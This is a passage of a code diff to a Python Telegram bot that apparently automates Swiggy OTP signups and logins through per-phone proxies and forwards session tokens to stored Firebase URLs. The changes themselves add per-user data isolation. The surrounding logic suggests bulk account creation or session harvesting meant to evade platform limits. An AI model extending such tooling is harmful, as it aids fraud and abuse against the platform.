         context.user_data["awaiting_fb_add"] = False
         added, errors = [], []
         for pl in _collect_panels_from_text(txt):
-            try: add_firebase_url(pl); added.append(_normalize_fb_url(pl))
+            try: add_firebase_url(uid, pl); added.append(_normalize_fb_url(pl))
             except Exception: pass
         if not added:
             for c in re.split(r"[\s,]+", txt):
                 c = c.strip()
                 if not c: continue
                 try:
-                    url = _normalize_fb_url(c); add_firebase_url(url); added.append(url)
+                    url = _normalize_fb_url(c); add_firebase_url(uid, url); added.append(url)
                 except ValueError as e: errors.append(f"{c}: {e}")
         msg = []
         if added:
             msg.append("✅ *Added:*"); msg += [f"• `{_short(u)}`" for u in added]
         if errors:
             msg.append("\n❌ *Skipped:*"); msg += [f"• {e}" for e in errors]
-        total_urls = load_firebase_urls()
+        total_urls = load_firebase_urls(uid)
         msg.append(f"\n🔥 Total saved: *{len(total_urls)}*")
         await _send_long_msg(update.message, "\n".join(msg), reply_markup=main_keyboard(uid)); return
     manual = context.user_data.get("manual")
@@ -764,6 +957,7 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             phone = _clean_phone(txt)
             if not phone:
                 await update.message.reply_text("❌ **Invalid Number!** Kripya theek 10 अंकों ka mobile number bhejein:", parse_mode="Markdown"); return
+            _proxy_ctx.set(u_sticky_proxy(uid, phone) or "")
             status_msg = await update.message.reply_text(f"⏳ Requesting OTP for `{phone}`...", parse_mode="Markdown")
             res = await request_otp(phone)
             if not res.get("ok"):
@@ -777,13 +971,14 @@ async def free_text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             if not (4 <= len(otp) <= 8):
                 await update.message.reply_text("❌ Valid OTP bhejo."); return
             pending = manual.get("pending") or {}; phone = manual.get("phone") or ""
+            _proxy_ctx.set(u_sticky_proxy(uid, phone) or "")
             status_msg = await update.message.reply_text("⏳ Verifying OTP with Swiggy server...")
             res = await verify_otp(pending, otp, name=SIGNUP_NAME)
             if not res.get("ok"):
                 await status_msg.edit_text(f"❌ **Verification Failed:** {res.get('msg')}", parse_mode="Markdown")
                 context.user_data.pop("manual", None); return
             session = res["session"]; _ensure_token(session); txt_json = session_json_text(session)
-            await _push_json(context.bot, chat_id, phone, txt_json)
+            await _push_json(context.bot, uid, chat_id, phone, txt_json)
             await status_msg.edit_text(
                 f"🎉 **Login Successful!** ✨\n━━━━━━━━━━━━━━━━━━━━━━\n"
                 f"📱 Mobile: `{phone}`\n🆔 Customer ID: `{session.get('customerId')}`\n\n"
@@ -796,23 +991,25 @@ async def fb_del_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
     if q.message and q.message.chat.type != "private":
         await q.answer("🚫 Private DM only.", show_alert=True); return
-    if not is_approved(q.from_user.id):
+    uid = q.from_user.id if q.from_user else 0
+    if not is_approved(uid):
         await q.answer("🚫 Access Denied.", show_alert=True); return
     await q.answer()
-    data = q.data or ""; urls = load_firebase_urls()
-    if data == "fb_del_all": clear_firebase_urls(); await q.edit_message_text("🗑 All removed."); return
+    data = q.data or ""; urls = load_firebase_urls(uid)
+    if data == "fb_del_all": clear_firebase_urls(uid); await q.edit_message_text("🗑 All removed."); return
     if data.startswith("fb_del:"):
         try: idx = int(data.split(":", 1)[1])
         except ValueError: await q.edit_message_text("❌ Invalid."); return
         if 0 <= idx < len(urls):
-            removed = urls.pop(idx); save_firebase_urls(urls)
+            removed = urls.pop(idx); save_firebase_urls(uid, urls)
             await q.edit_message_text(f"🗑 Removed `{_short(removed)}`\nRemaining: *{len(urls)}*", parse_mode="Markdown")
 
 async def proxy_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
     if q.message and q.message.chat.type != "private":
         await q.answer("🚫 Private DM only.", show_alert=True); return
-    if not is_approved(q.from_user.id):
+    uid = q.from_user.id if q.from_user else 0
+    if not is_approved(uid):
         await q.answer("🚫 Access Denied.", show_alert=True); return
     await q.answer()
     data = q.data or ""
@@ -822,9 +1019,9 @@ async def proxy_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "📥 Send one or more proxies, one per line:\n"
             "• `http://user:pass@host:port`\n• `socks5://host:port`\n• `host:port`\n• `host:port:user:pass`\n\n"
             "Send `/cancel` to abort.", parse_mode="Markdown"); return
-    if data == "px:clear": proxy_clear(); await q.edit_message_text("🧹 All proxies cleared."); return
+    if data == "px:clear": u_proxy_clear(uid); await q.edit_message_text("🧹 All proxies cleared."); return
     if data == "px:rm":
-        plist = proxy_list()
+        plist = u_proxy_list(uid)
         if not plist: await q.edit_message_text("No proxies to remove."); return
         rows = []
         for i, p in enumerate(plist[:20]):
@@ -832,11 +1029,11 @@ async def proxy_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         rows.append([InlineKeyboardButton("◀️ Back", callback_data="px:back")])
         await q.edit_message_text("Pick to remove:", reply_markup=InlineKeyboardMarkup(rows)); return
     if data.startswith("px:del:"):
-        idx = int(data.split(":")[2]); ok, msg = proxy_remove(idx); plist = proxy_list()
+        idx = int(data.split(":")[2]); ok, msg = u_proxy_remove(uid, idx); plist = u_proxy_list(uid)
         body = (f"🗑 Removed: `{mask_proxy(msg)}`\n" if ok else f"❌ {msg}\n") + f"Remaining: *{len(plist)}*"
         await q.edit_message_text(body, parse_mode="Markdown"); return
     if data == "px:back":
-        plist = proxy_list(); lines = [f"🌐 *Proxies:* {len(plist)}"]
+        plist = u_proxy_list(uid); lines = [f"🌐 *Proxies:* {len(plist)}"]
         if plist:
             for i, p in enumerate(plist[:20], 1): lines.append(f"{i}. `{mask_proxy(p)}`")
         else: lines.append("_None configured._")
@@ -884,26 +1081,25 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
             parse_mode="Markdown", reply_markup=admin_keyboard())
         return
     if data == "adm:clear_fb":
-        await q.edit_message_text("⚠️ *Clear ALL Firebase URLs?*", parse_mode="Markdown",
+        await q.edit_message_text("⚠️ *Clear ALL of YOUR Firebase URLs?*", parse_mode="Markdown",
             reply_markup=InlineKeyboardMarkup([[
                 InlineKeyboardButton("✅ Yes, clear", callback_data="adm:clear_fb_yes"),
                 InlineKeyboardButton("❌ Cancel", callback_data="adm:panel")]])); return
     if data == "adm:clear_fb_yes":
-        clear_firebase_urls()
-        await q.edit_message_text("🔥 *All Firebase URLs cleared.*", parse_mode="Markdown", reply_markup=admin_keyboard()); return
+        clear_firebase_urls(uid)
+        await q.edit_message_text("🔥 *Your Firebase URLs cleared.*", parse_mode="Markdown", reply_markup=admin_keyboard()); return
     if data == "adm:panel":
         extra_users = [u for u in bot_users if u not in ADMIN_IDS and is_approved(u)]
         await q.edit_message_text(
             f"🛠 *Admin Panel*\n"
             f"Owner ID: `{', '.join(str(a) for a in sorted(ADMIN_IDS))}`\n"
             f"Added Users: *{len(extra_users)}*\n"
-            f"Mode: *Private DM Only*",
+            f"Mode: *Private DM Only (100% Isolated Data)*",
             parse_mode="Markdown", reply_markup=admin_keyboard()); return
 
 # ─── MAIN ───
 def main():
-    active_sessions.clear()
-    load_bot_users(); load_stale(); load_done_phones(); load_proxies_into_memory()
+    load_bot_users()
 
     def _exc_handler(loop, context):
         msg = context.get("message", "")
@@ -926,7 +1122,7 @@ def main():
     app.add_handler(CallbackQueryHandler(fb_del_callback, pattern=r"^fb_del"))
     app.add_handler(CallbackQueryHandler(proxy_callback, pattern=r"^px:"))
     app.add_handler(CallbackQueryHandler(admin_callback, pattern=r"^adm:"))
-    log.info(f"🌐 v5 private DM ready · admins={sorted(ADMIN_IDS)} · proxies={len(PROXY_LIST)} · name={SIGNUP_NAME} · sms_wait={int(SMS_WAIT_TIMEOUT)}s")
+    log.info(f"🌐 v5 private DM ready (isolated per user) · admins={sorted(ADMIN_IDS)} · name={SIGNUP_NAME} · sms_wait={int(SMS_WAIT_TIMEOUT)}s")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 if __name__ == "__main__":
